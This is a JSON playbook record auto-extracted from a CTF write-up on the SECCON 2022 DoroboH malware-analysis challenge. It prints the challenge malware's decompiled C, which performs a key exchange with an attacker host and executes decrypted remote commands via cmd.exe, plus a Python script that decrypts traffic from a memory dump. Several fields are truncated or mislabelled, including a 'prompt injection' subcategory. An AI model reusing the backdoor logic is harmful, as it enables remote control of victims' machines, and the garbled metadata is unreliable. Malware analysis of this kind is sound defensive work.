@@ -1,0 +1,163 @@
+{
+  "id": "justcatthefish-ctf-writeups-9df76ddf66c2",
+  "technique_id": "TECH-B56AC64DD51E05CE",
+  "name": "DoroboH challenge",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "ai_prompt_injection",
+  "platform": "2022 11 12 SECCONQuals",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Description: I found a suspicious process named \"araiguma.exe\" running on my computer. Before removing it, I captured my network and dumped the process memory. Could you investigate what the malware is doing? Download: https://drive.google.com/file/d/1KeEBMik_Dks4s5ikzDwcpLvFjMjevyyQ/view",
+  "concept": "We need to find the neccessary function offsets and the address of the hKey variable in the dump. I loaded the dump into IDA Pro, used \"Jump to address\" to navigate to 0x401550, defined a function there, and then navigated to the first call site in the araiguma binary from the Stack trace view (which can be opened using Debugger -> Debugger windows). While the imported functions are still unnamed, and this probably could be fixed somehow, it was not a big problem for me as I had the import names in the IDA with the actual binary. We can see that we are waiting on the innermost recv call, after the key exchange has been completed. This means we need to get the hKey pointer. Unfortunately, IDA",
+  "objective": "Reproduce the documented solution for DoroboH challenge and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Initial decompilation",
+    "The script"
+  ],
+  "flag_method": {
+    "method": "The write-up states: the flag was present in the",
+    "location": "solution text",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "justcatthefish/ctf-writeups",
+    "url": "https://github.com/justcatthefish/ctf-writeups/blob/a4f88dd9865412f41b1981fa88e5893db01e20cc/2022-11-12-SECCONQuals/DoroboH/README.md",
+    "author": "justcatthefish",
+    "license": "not stated",
+    "path": "2022-11-12-SECCONQuals/DoroboH/README.md",
+    "commit": "a4f88dd9865412f41b1981fa88e5893db01e20cc",
+    "retrieved_at": "2026-11-26T11:06:00.802949+00:00",
+    "content_sha256": "e53656d2cd9b85a88b2b6e0c42a03b0ecc7c1fd4a497b08456b3393292796ffd",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "5793265370e0f7df5aeafdee65604e8cbf548fb85bbb31373b5f74b9e183a42e",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/justcatthefish/ctf-writeups/blob/a4f88dd9865412f41b1981fa88e5893db01e20cc/2022-11-12-SECCONQuals/DoroboH/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/justcatthefish/ctf-writeups/blob/a4f88dd9865412f41b1981fa88e5893db01e20cc/2022-11-12-SECCONQuals/DoroboH/README.md"
+  ],
+  "source_repository": "justcatthefish/ctf-writeups",
+  "author": "justcatthefish",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T11:06:00.802990+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "DoroboH challenge",
+      "ai_prompt_injection",
+      "2022 11 12 SECCONQuals"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "initial-decompilation",
+      "phase": "analysis",
+      "title": "Initial decompilation",
+      "action": "I loaded the program into IDA Pro, and got a pretty nice decompilation: I also did a quick look at the other functions and initializers to make sure there wasn't any hidden code, but nothing caught my attention. The IAT_start function call is weird and is caused by symbol overlap, it is actually a call to CryptAcquireContextA. This program does some kind of key exchange with the attacker's server (located in LAN, so even if you ran this program nothing terrible should have happened), then receiv",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "int __cdecl main(int argc, const char **argv, const char **envp)\n{\n  DWORD dwBytes; // [rsp+38h] [rbp-48h] BYREF\n  int dwBytes_4; // [rsp+3Ch] [rbp-44h] BYREF\n  struct sockaddr name; // [rsp+40h] [rbp-40h] BYREF\n  struct WSAData WSAData; // [rsp+50h] [rbp-30h] BYREF\n  char buf[4]; // [rsp+1F0h] [rbp+170h] BYREF\n  DWORD pdwDataLen; // [rsp+1F4h] [rbp+174h] BYREF\n  HCRYPTKEY hKey; // [rsp+1F8h] [rbp+178h] BYREF\n  HCRYPTKEY phKey; // [rsp+200h] [rbp+180h] BYREF\n  HCRYPTPROV hProv; // [rsp+208h] [rbp+188h] BYREF\n  BYTE v13[4]; // [rsp+210h] [rbp+190h] BYREF\n  void *v14; // [rsp+218h] [rbp+198h]\n  BYTE pbData[4]; // [rsp+220h] [rbp+1A0h] BYREF\n  void *v16; // [rsp+228h] [rbp+1A8h]\n  LPCSTR lpParameters; // [rsp+238h] [rbp+1B8h]\n  BYTE *v18; // [rsp+240h] [rbp+1C0h]\n  SOCKET s; // [rsp+248h] [rbp+1C8h]\n  BYTE *v20; // [rsp+250h] [rbp+1D0h]\n  HANDLE hHeap; // [rsp+258h] [rbp+1D8h]\n\n  _main();\n  *(_DWORD *)pbData = 64;\n  v16 = &g_P;\n  *(_DWORD *)v13 = 64;\n  v14 = &g_G;\n  hHeap = GetProcessHeap();\n  if ( !hHeap )\n    return 1;\n  if ( !(unsigned int)_IAT_start__(\n                        &hProv,\n                        0i64,\n                        \"Microsoft Enhanced DSS and Diffie-Hellman Cryptographic Provider\",\n                        13i64,\n                        -268435456) )\n    return 1;\n  if ( CryptGenKey(hProv, 0xAA02u, 0x2000041u, &phKey)\n    && CryptSetKeyParam(phKey, 0xBu, pbData, 0)\n    && CryptSetKeyParam(phKey, 0xCu, v13, 0)\n    && CryptSetKeyParam(phKey, 0xEu, 0i64, 0) )\n  {\n    if ( CryptExportKey(phKey, 0i64, 6u, 0, 0i64, &pdwDataLen) )\n    {\n      v20 = (BYTE *)HeapAlloc(hHeap, 0, pdwDataLen);\n      if ( v20 )\n      {\n        if ( CryptExportKey(phKey, 0i64, 6u, 0, v20, &pdwDataLen) )\n        {\n          WSAStartup(2u, &WSAData);\n          s = socket(2, 1, 0);\n          name.sa_family = 2;\n          *(_WORD *)name.sa_data = htons(0x1F90u);\n          inet_pton(2, \"{target_ip}\", &name.sa_data[2]);\n          if ( !connect(s, &name, 16) )\n          {\n            send(s, (const char *)&pdwDataLen, 4, 0);\n            send(s, (const char *)v20, pdwDataLen, 0);\n            recv(s, buf, 4, 0);\n            v18 = (BYTE *)HeapAlloc(hHeap, 0, *(unsigned int *)buf);\n            if ( v18 )\n            {\n              recv(s, (char *)v18, *(int *)buf, 0);\n              if ( CryptImportKey(hProv, v18, *(DWORD *)buf, phKey, 0, &hKey) )\n              {\n                dwBytes_4 = 26625;\n                if ( CryptSetKeyParam(hKey, 7u, (const BYTE *)&dwBytes_4, 0) )\n                {\n                  memset(v18, 0, *(unsigned int *)buf);\n                  while ( recv(s, (char *)&dwBytes, 4, 0) == 4 )\n                  {\n                    lpParameters = (LPCSTR)HeapAlloc(hHeap, 0, dwBytes);\n                    if ( !lpParameters )\n                      break;\n                    recv(s, (char *)lpParameters, dwBytes, 0);\n                    if ( !CryptDecrypt(hKey, 0i64, 1, 0, (BYTE *)lpParameters, &dwBytes) )\n                    {\n                      HeapFree(hHeap, 0, (LPVOID)lpParameters);\n                      break;\n                    }\n                    ShellExecuteA(0i64, \"open\", \"cmd.exe\", lpParameters, 0i64, 0);\n                    memset((void *)lpParameters, 0, dwBytes);\n                    HeapFree(hHeap, 0, (LPVOID)lpParameters);\n                  }\n                }\n              }\n              HeapFree(hHeap, 0, v18);\n            }\n            closesocket(s);\n          }\n          WSACleanup();\n        }\n        HeapFree(hHeap, 0, v20);\n      }\n    }\n    CryptDestroyKey(phKey);\n  }\n  CryptReleaseContext(hProv, 0);\n  return 0;\n}",
+      "language": "cpp",
+      "tool": "",
+      "expected": "revealed that this would be rather difficult due to multiple levels of pointer indirection.",
+      "next_step": "The script",
+      "fallback": "if you ran this program nothing terrible should have happened), then receives messages from the attacker, each prefixed with a 4 byte length, decrypts them and executes cmd.",
+      "risk": "low"
+    },
+    {
+      "id": "the-script",
+      "phase": "analysis",
+      "title": "The script",
+      "action": "Now we can write a Python script using the dumpulator library. The API is rather simple, however it apparently does not support calling functions with more than 4 parameters. However, we can still push values onto the stack, so we can push the extra values onto the stack before calling CryptDecrypt. An important fact is that the Microsoft ABI specified that there is a 0x20 shadow space before the arguments begin, so I filled that space with zeros. Otherwise, this script was quite straightforward",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from dumpulator import Dumpulator\nimport struct\n\nCryptDecrypt = 0x7FFA9E0BF410\nhKey = 0xF62E0\n\npk = bytes([0x8c, 0x28, 0xc2, 0x0d, 0x02, 0x7a, 0xa8, 0xbc, 0x9a, 0x71, 0xb1, 0x07, 0x02, 0x24, 0x21, 0xe9, 0x07, 0x34, 0x0d, 0xe0, 0xf9, 0xa4, 0xc5, 0x40, 0x61, 0x1f, 0x2d, 0x95, 0xb5, 0x60, 0xf8, 0x43, 0x5f, 0xdb, 0x44, 0xec, 0xb3, 0x88, 0x76, 0xdd, 0xab, 0x1f, 0xe3, 0xff, 0xca, 0xf2, 0x6a, 0xeb, 0x65, 0xb7, 0xf7, 0xf4, 0xd1, 0xd0, 0xbc, 0x6c, 0xee, 0xc5, 0x21, 0xc7, 0x7c, 0x27, 0xcd, 0x0f, 0xfb, 0xa4, 0xa9, 0xd0, 0x07, 0x22, 0x8c, 0x47, 0x82, 0x88, 0xb9, 0x06, 0xb6, 0x4d, 0x83, 0x2b, 0xe9, 0x82, 0x2e, 0x12, 0x3e, 0xc4, 0xa5, 0xab, 0xbc, 0x15, 0x5a, 0x24, 0xb6, 0x3a, 0x8c, 0x65, 0x7c, 0x05, 0xff, 0x61, 0x48, 0x12, 0x4f])\n#pk = bytes([0x8c, 0x28, 0xc2, 0x0d, 0x02, 0x7a, 0xa8, 0xbc, 0x9a, 0x6b, 0xd4, 0x36, 0x24, 0x0c, 0x1d, 0xf7, 0x3e, 0x27, 0x14, 0xbf, 0xab, 0xae, 0xfb, 0x7d, 0x34, 0x06, 0x35, 0xdf, 0x91, 0x74, 0xe2, 0x47, 0x19, 0xdd, 0x3b, 0xcc, 0xe8, 0x95, 0x72, 0xdd, 0xad, 0x49, 0xac, 0x8c, 0x93, 0xf1, 0x22, 0xaa, 0x61, 0xad, 0xa3, 0xf3, 0xcb, 0x8a, 0xa1, 0x28, 0x8b, 0xab, 0x33, 0x95, 0x71, 0x69, 0xfd, 0x04, 0xc4, 0x82, 0xa7, 0x97, 0x55, 0x6f, 0xf0, 0x67, 0xcc, 0xb2, 0xb0, 0x31, 0xb6, 0x4c, 0x9b, 0x03, 0xe5, 0x86, 0x14, 0x20, 0x15, 0xd5, 0xbf, 0xa6, 0xa1, 0x19, 0x4b, 0x0c, 0xb9, 0x39, 0x83, 0x2c, 0x26, 0x09, 0xf3, 0x18, 0x4f, 0x18])\n\ndp = Dumpulator(\"araiguma.DMP\")\n\nbuf_addr = dp.allocate(256+4)\ndp.write(buf_addr, pk) # packet data\ndp.write(buf_addr+256, struct.pack('<I', len(pk))) # length\n\ndp.push(buf_addr+256) # pointer to length\ndp.push(buf_addr) # pointer to data\ndp.push(0) # padding required due to Windows ABI\ndp.push(0)\ndp.push(0)\ndp.push(0)\ndp.call(CryptDecrypt, [hKey, 0, 1, 0])\ndecrypted = dp.read(buf_addr, len(pk))\nprint(decrypted)",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "initial-decompilation",
+      "phase": "analysis",
+      "title": "Initial decompilation",
+      "action": "I loaded the program into IDA Pro, and got a pretty nice decompilation: I also did a quick look at the other functions and initializers to make sure there wasn't any hidden code, but nothing caught my attention. The IAT_start function call is weird and is caused by symbol overlap, it is actually a call to CryptAcquireContextA. This program does some kind of key exchange with the attacker's server (located in LAN, so even if you ran this program nothing terrible should have happened), then receiv",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "int __cdecl main(int argc, const char **argv, const char **envp)\n{\n  DWORD dwBytes; // [rsp+38h] [rbp-48h] BYREF\n  int dwBytes_4; // [rsp+3Ch] [rbp-44h] BYREF\n  struct sockaddr name; // [rsp+40h] [rbp-40h] BYREF\n  struct WSAData WSAData; // [rsp+50h] [rbp-30h] BYREF\n  char buf[4]; // [rsp+1F0h] [rbp+170h] BYREF\n  DWORD pdwDataLen; // [rsp+1F4h] [rbp+174h] BYREF\n  HCRYPTKEY hKey; // [rsp+1F8h] [rbp+178h] BYREF\n  HCRYPTKEY phKey; // [rsp+200h] [rbp+180h] BYREF\n  HCRYPTPROV hProv; // [rsp+208h] [rbp+188h] BYREF\n  BYTE v13[4]; // [rsp+210h] [rbp+190h] BYREF\n  void *v14; // [rsp+218h] [rbp+198h]\n  BYTE pbData[4]; // [rsp+220h] [rbp+1A0h] BYREF\n  void *v16; // [rsp+228h] [rbp+1A8h]\n  LPCSTR lpParameters; // [rsp+238h] [rbp+1B8h]\n  BYTE *v18; // [rsp+240h] [rbp+1C0h]\n  SOCKET s; // [rsp+248h] [rbp+1C8h]\n  BYTE *v20; // [rsp+250h] [rbp+1D0h]\n  HANDLE hHeap; // [rsp+258h] [rbp+1D8h]\n\n  _main();\n  *(_DWORD *)pbData = 64;\n  v16 = &g_P;\n  *(_DWORD *)v13 = 64;\n  v14 = &g_G;\n  hHeap = GetProcessHeap();\n  if ( !hHeap )\n    return 1;\n  if ( !(unsigned int)_IAT_start__(\n                        &hProv,\n                        0i64,\n                        \"Microsoft Enhanced DSS and Diffie-Hellman Cryptographic Provider\",\n                        13i64,\n                        -268435456) )\n    return 1;\n  if ( CryptGenKey(hProv, 0xAA02u, 0x2000041u, &phKey)\n    && CryptSetKeyParam(phKey, 0xBu, pbData, 0)\n    && CryptSetKeyParam(phKey, 0xCu, v13, 0)\n    && CryptSetKeyParam(phKey, 0xEu, 0i64, 0) )\n  {\n    if ( CryptExportKey(phKey, 0i64, 6u, 0, 0i64, &pdwDataLen) )\n    {\n      v20 = (BYTE *)HeapAlloc(hHeap, 0, pdwDataLen);\n      if ( v20 )\n      {\n        if ( CryptExportKey(phKey, 0i64, 6u, 0, v20, &pdwDataLen) )\n        {\n          WSAStartup(2u, &WSAData);\n          s = socket(2, 1, 0);\n          name.sa_family = 2;\n          *(_WORD *)name.sa_data = htons(0x1F90u);\n          inet_pton(2, \"{target_ip}\", &name.sa_data[2]);\n          if ( !connect(s, &name, 16) )\n          {\n            send(s, (const char *)&pdwDataLen, 4, 0);\n            send(s, (const char *)v20, pdwDataLen, 0);\n            recv(s, buf, 4, 0);\n            v18 = (BYTE *)HeapAlloc(hHeap, 0, *(unsigned int *)buf);\n            if ( v18 )\n            {\n              recv(s, (char *)v18, *(int *)buf, 0);\n              if ( CryptImportKey(hProv, v18, *(DWORD *)buf, phKey, 0, &hKey) )\n              {\n                dwBytes_4 = 26625;\n                if ( CryptSetKeyParam(hKey, 7u, (const BYTE *)&dwBytes_4, 0) )\n                {\n                  memset(v18, 0, *(unsigned int *)buf);\n                  while ( recv(s, (char *)&dwBytes, 4, 0) == 4 )\n                  {\n                    lpParameters = (LPCSTR)HeapAlloc(hHeap, 0, dwBytes);\n                    if ( !lpParameters )\n                      break;\n                    recv(s, (char *)lpParameters, dwBytes, 0);\n                    if ( !CryptDecrypt(hKey, 0i64, 1, 0, (BYTE *)lpParameters, &dwBytes) )\n                    {\n                      HeapFree(hHeap, 0, (LPVOID)lpParameters);\n                      break;\n                    }\n                    ShellExecuteA(0i64, \"open\", \"cmd.exe\", lpParameters, 0i64, 0);\n                    memset((void *)lpParameters, 0, dwBytes);\n                    HeapFree(hHeap, 0, (LPVOID)lpParameters);\n                  }\n                }\n              }\n              HeapFree(hHeap, 0, v18);\n            }\n            closesocket(s);\n          }\n          WSACleanup();\n        }\n        HeapFree(hHeap, 0, v20);\n      }\n    }\n    CryptDestroyKey(phKey);\n  }\n  CryptReleaseContext(hProv, 0);\n  return 0;\n}",
+      "language": "cpp",
+      "tool": "",
+      "expected": "revealed that this would be rather difficult due to multiple levels of pointer indirection.",
+      "next_step": "The script",
+      "fallback": "if you ran this program nothing terrible should have happened), then receives messages from the attacker, each prefixed with a 4 byte length, decrypts them and executes cmd.",
+      "risk": "low"
+    },
+    {
+      "id": "the-script",
+      "phase": "analysis",
+      "title": "The script",
+      "action": "Now we can write a Python script using the dumpulator library. The API is rather simple, however it apparently does not support calling functions with more than 4 parameters. However, we can still push values onto the stack, so we can push the extra values onto the stack before calling CryptDecrypt. An important fact is that the Microsoft ABI specified that there is a 0x20 shadow space before the arguments begin, so I filled that space with zeros. Otherwise, this script was quite straightforward",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from dumpulator import Dumpulator\nimport struct\n\nCryptDecrypt = 0x7FFA9E0BF410\nhKey = 0xF62E0\n\npk = bytes([0x8c, 0x28, 0xc2, 0x0d, 0x02, 0x7a, 0xa8, 0xbc, 0x9a, 0x71, 0xb1, 0x07, 0x02, 0x24, 0x21, 0xe9, 0x07, 0x34, 0x0d, 0xe0, 0xf9, 0xa4, 0xc5, 0x40, 0x61, 0x1f, 0x2d, 0x95, 0xb5, 0x60, 0xf8, 0x43, 0x5f, 0xdb, 0x44, 0xec, 0xb3, 0x88, 0x76, 0xdd, 0xab, 0x1f, 0xe3, 0xff, 0xca, 0xf2, 0x6a, 0xeb, 0x65, 0xb7, 0xf7, 0xf4, 0xd1, 0xd0, 0xbc, 0x6c, 0xee, 0xc5, 0x21, 0xc7, 0x7c, 0x27, 0xcd, 0x0f, 0xfb, 0xa4, 0xa9, 0xd0, 0x07, 0x22, 0x8c, 0x47, 0x82, 0x88, 0xb9, 0x06, 0xb6, 0x4d, 0x83, 0x2b, 0xe9, 0x82, 0x2e, 0x12, 0x3e, 0xc4, 0xa5, 0xab, 0xbc, 0x15, 0x5a, 0x24, 0xb6, 0x3a, 0x8c, 0x65, 0x7c, 0x05, 0xff, 0x61, 0x48, 0x12, 0x4f])\n#pk = bytes([0x8c, 0x28, 0xc2, 0x0d, 0x02, 0x7a, 0xa8, 0xbc, 0x9a, 0x6b, 0xd4, 0x36, 0x24, 0x0c, 0x1d, 0xf7, 0x3e, 0x27, 0x14, 0xbf, 0xab, 0xae, 0xfb, 0x7d, 0x34, 0x06, 0x35, 0xdf, 0x91, 0x74, 0xe2, 0x47, 0x19, 0xdd, 0x3b, 0xcc, 0xe8, 0x95, 0x72, 0xdd, 0xad, 0x49, 0xac, 0x8c, 0x93, 0xf1, 0x22, 0xaa, 0x61, 0xad, 0xa3, 0xf3, 0xcb, 0x8a, 0xa1, 0x28, 0x8b, 0xab, 0x33, 0x95, 0x71, 0x69, 0xfd, 0x04, 0xc4, 0x82, 0xa7, 0x97, 0x55, 0x6f, 0xf0, 0x67, 0xcc, 0xb2, 0xb0, 0x31, 0xb6, 0x4c, 0x9b, 0x03, 0xe5, 0x86, 0x14, 0x20, 0x15, 0xd5, 0xbf, 0xa6, 0xa1, 0x19, 0x4b, 0x0c, 0xb9, 0x39, 0x83, 0x2c, 0x26, 0x09, 0xf3, 0x18, 0x4f, 0x18])\n\ndp = Dumpulator(\"araiguma.DMP\")\n\nbuf_addr = dp.allocate(256+4)\ndp.write(buf_addr, pk) # packet data\ndp.write(buf_addr+256, struct.pack('<I', len(pk))) # length\n\ndp.push(buf_addr+256) # pointer to length\ndp.push(buf_addr) # pointer to data\ndp.push(0) # padding required due to Windows ABI\ndp.push(0)\ndp.push(0)\ndp.push(0)\ndp.call(CryptDecrypt, [hKey, 0, 1, 0])\ndecrypted = dp.read(buf_addr, len(pk))\nprint(decrypted)",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "file",
+    "wireshark",
+    "ida"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T11:06:00.988512+00:00",
+  "updated_at": "2026-11-26T11:06:00.988525+00:00"
+}
